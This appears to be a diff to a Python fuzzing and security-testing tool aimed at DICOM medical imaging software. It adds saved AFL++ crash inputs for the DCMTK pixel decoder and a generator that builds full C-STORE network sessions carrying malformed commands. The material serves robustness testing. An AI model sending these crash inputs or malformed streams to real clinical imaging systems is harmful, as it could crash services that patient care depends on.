+                'source': 'AFL++ DCMTK pixel-decode saved crash',
+                'target': 'dcmtk-pixel',
+                'bug_class': 'geometry-vs-pixeldata-mismatch',
+                'target_field': '(0028,0010) Rows / (7FE0,0010) Pixel Data',
+                'delivery_hint': 'file',
+            },
+        )
+
+    @classmethod
+    def dcmtk_ybr_afl_saved_crash(cls) -> AttackResult:
+        return AttackResult(
+            name='dcmtk_ybr_afl_saved_ybr_rows_overflow_crash',
+            category='fuzzer_regression',
+            payload=cls._decode_b64z(cls._DCMTK_YBR_AFL_CRASH_B64Z),
+            description='Exact saved AFL++ DCMTK pixel-decode crash input for YBR_FULL undersized Pixel Data with huge Rows',
+            expected_behavior='DICOM image loader should validate geometry against stored pixel data without a signal',
+            metadata={
+                'source': 'AFL++ DCMTK pixel-decode saved crash',
+                'target': 'dcmtk-pixel',
+                'sha256': 'C19126C54D790DA74B4B81DD02EFB4407A894F2CB00999C57A91D4E09A82744F',
+                'bug_class': 'geometry-vs-pixeldata-mismatch',
+                'target_field': '(0028,0010) Rows / (7FE0,0010) Pixel Data',
+                'delivery_hint': 'file',
+            },
+        )
+
+    @classmethod
+    def verified_20260728_afl_findings(cls) -> Generator[AttackResult, None, None]:
+        bundle = cls._decode_b64z(cls._VERIFIED_20260728_AFL_BUNDLE_B64Z)
+        offset = 0
+        for item in cls._VERIFIED_20260728_AFL_MANIFEST:
+            size = int(item['size_bytes'])
+            payload = bundle[offset:offset + size]
+            offset += size
+            metadata = dict(item)
+            metadata.update({
+                'verified_batch': 'verified-fuzzing-results-20260728',
+                'source': 'verified-fuzzing-results-20260728',
+                'delivery_hint': 'file',
+            })
+            yield AttackResult(
+                name=str(item['name']),
+                category='fuzzer_regression',
+                payload=payload,
+                description=(
+                    f"Exact verified AFL++ {item['target']} {item['kind']} "
+                    f"artifact {item['verified_id']} from "
+                    "verified-fuzzing-results-20260728"
+                ),
+                expected_behavior=(
+                    f"{item['target']} and C-STORE delivery should handle the "
+                    "saved finding input without reproducing the verified fault"
+                ),
+                metadata=metadata,
+            )
+
+    @classmethod
+    def all(cls) -> Generator[AttackResult, None, None]:
+        yield cls.dcmtk_path_afl_saved_crash()
+        yield cls.dcmtk_ybr_afl_saved_crash()
+        yield from cls.verified_20260728_afl_findings()
+        yield cls.dcmtk_shared_functional_groups_path_vr()
+        yield cls.dcmtk_ybr_undersized_rows_overflow()
 
 
 # =============================================================================
@@ -6851,55 +9914,79 @@ class ProtocolSeedGenerator:
                     payload=b'',
                     description=f'Generation error: {e}',
                     expected_behavior='N/A',
-                    success=False,
+                    verdict=AttackVerdict.TOOL_ERROR,
                     metadata={'error': str(e)},
                 )
 
     @staticmethod
     def fuzz_cstore(sop_class_uid: str = None,
                     count: int = 100) -> Generator[AttackResult, None, None]:
-        """Yield fuzzed C-STORE-RQ payloads."""
+        """Yield complete DUL streams carrying malformed C-STORE commands."""
         sop_class = sop_class_uid or CT_IMAGE_STORAGE_SOP_CLASS_UID
 
         for i in range(count):
             try:
+                sop_instance = f'1.2.3.{i}'
+                cmd = C_STORE_RQ(
+                    affected_sop_class_uid=sop_class,
+                    affected_sop_instance_uid=sop_instance,
+                    message_id=(i % 0xFFFF) + 1,
+                )
                 if i % 5 == 0:
-                    cmd = C_STORE_RQ(
-                        command_group_length=random.choice([0, 10, 0xFFFF, 0xFFFFFFFF]),
-                        affected_sop_class_uid=_uid_to_bytes(sop_class),
-                        affected_sop_instance_uid=f'1.2.3.{i}'.encode(),
-                        message_id=random.randint(1, 65535),
-                    )
+                    command_bytes = bytearray(raw(cmd))
+                    struct.pack_into(
+                        '<I', command_bytes, 8,
+                        (0, 10, 0xFFFF, 0xFFFFFFFF)[(i // 5) % 4])
                     mutation = 'group_length'
                 elif i % 5 == 1:
-                    cmd = C_STORE_RQ(
-                        command_group_length=100,
-                        affected_sop_class_uid=b'1.2.3.4.5',
-                        affected_sop_instance_uid=b'1.2.3.4.5.6.7',
-                        message_id=1,
-                    )
+                    command_bytes = bytearray(raw(cmd))
+                    command_bytes[-1:] = b'X'
                     mutation = 'odd_length_uid'
                 elif i % 5 == 2:
-                    cmd = C_STORE_RQ(
-                        affected_sop_class_uid=sop_class,
-                        affected_sop_instance_uid=f'1.2.3.{i}',
-                        message_id=1,
-                    )
                     cmd.command_field = 0xDEAD
+                    command_bytes = bytearray(raw(cmd))
                     mutation = 'invalid_command'
+                elif i % 5 == 3:
+                    cmd.priority = 0xFFFF
+                    command_bytes = bytearray(raw(cmd))
+                    mutation = 'invalid_priority'
                 else:
-                    cmd = fuzz(C_STORE_RQ())
-                    cmd.affected_sop_class_uid = sop_class
-                    cmd.affected_sop_instance_uid = f'1.2.3.{i}'
-                    mutation = 'scapy_fuzz'
+                    cmd.data_set_type = 0x0101
+                    command_bytes = bytearray(raw(cmd))
+                    mutation = 'dataset_type_mismatch'
+
+                association = raw(
+                    DICOM() / A_ASSOCIATE_RQ(
+                        called_ae_title='TARGET',
+                        calling_ae_title='C_SCARE',
+                        variable_items=[
+                            DICOMVariableItem() / DICOMApplicationContext(),
+                            build_presentation_context_rq(
+                                1, sop_class, [EXPLICIT_VR_LITTLE_ENDIAN_UID]),
+                            build_user_information(),
+                        ]))
+                pdata = raw(DICOM() / P_DATA_TF(pdv_items=[
+                    PresentationDataValueItem(
+                        context_id=1, data=bytes(command_bytes),
+                        is_command=1, is_last=1),
+                    PresentationDataValueItem(
+                        context_id=1, data=minimal_dataset(),
+                        is_command=0, is_last=1),
+                ]))
+                release = raw(DICOM() / A_RELEASE_RQ())
+                steps = [association, pdata, release]
 
                 yield AttackResult(
                     name=f'fuzz_cstore_{i}',
                     category='fuzzer',
-                    payload=raw(cmd),
+                    payload=b''.join(steps),
                     description=f'Fuzzed C-STORE-RQ #{i}',
                     expected_behavior='Target should handle gracefully',
-                    metadata={'mutation': mutation},
+                    metadata={
+                        'mutation': mutation,
+                        'steps': steps,
+                        'coverage_scope': 'cstore-command-and-dataset',
+                    },
                 )
             except Exception as e:
                 yield AttackResult(
@@ -6908,7 +9995,7 @@ class ProtocolSeedGenerator:
                     payload=b'',
                     description=f'Generation error: {e}',
                     expected_behavior='N/A',
-                    success=False,
+                    verdict=AttackVerdict.TOOL_ERROR,
                     metadata={'error': str(e)},
                 )
 
@@ -6940,7 +10027,6 @@ class TargetedSeedGenerator:
     def __init__(self, pydicom_dataset):
         """Initialize with pydicom dataset."""
         self.source = pydicom_dataset
-        self.corruptor = Corruptor(pydicom_dataset)
     
     def target_vr_parser(self, vr: str) -> Generator[AttackResult, None, None]:
         """Generate attacks targeting specific VR parser."""
@@ -7040,7 +10126,7 @@ class CombinedAttacks:
     @staticmethod
     def zero_length_dataset() -> AttackResult:
         """C-STORE with empty dataset."""
-        return CombinedAttacks.corrupt_store(
+        result = CombinedAttacks.corrupt_store(
             AttackResult(
                 name='zero_length',
                 category='combined',
@@ -7049,6 +10135,8 @@ class CombinedAttacks:
                 expected_behavior='Should reject',
             ),
         )
+        result.metadata['bug_class'] = 'empty-dataset'
+        return result
 
     @staticmethod
     def bitflip_corruption(dataset: bytes,
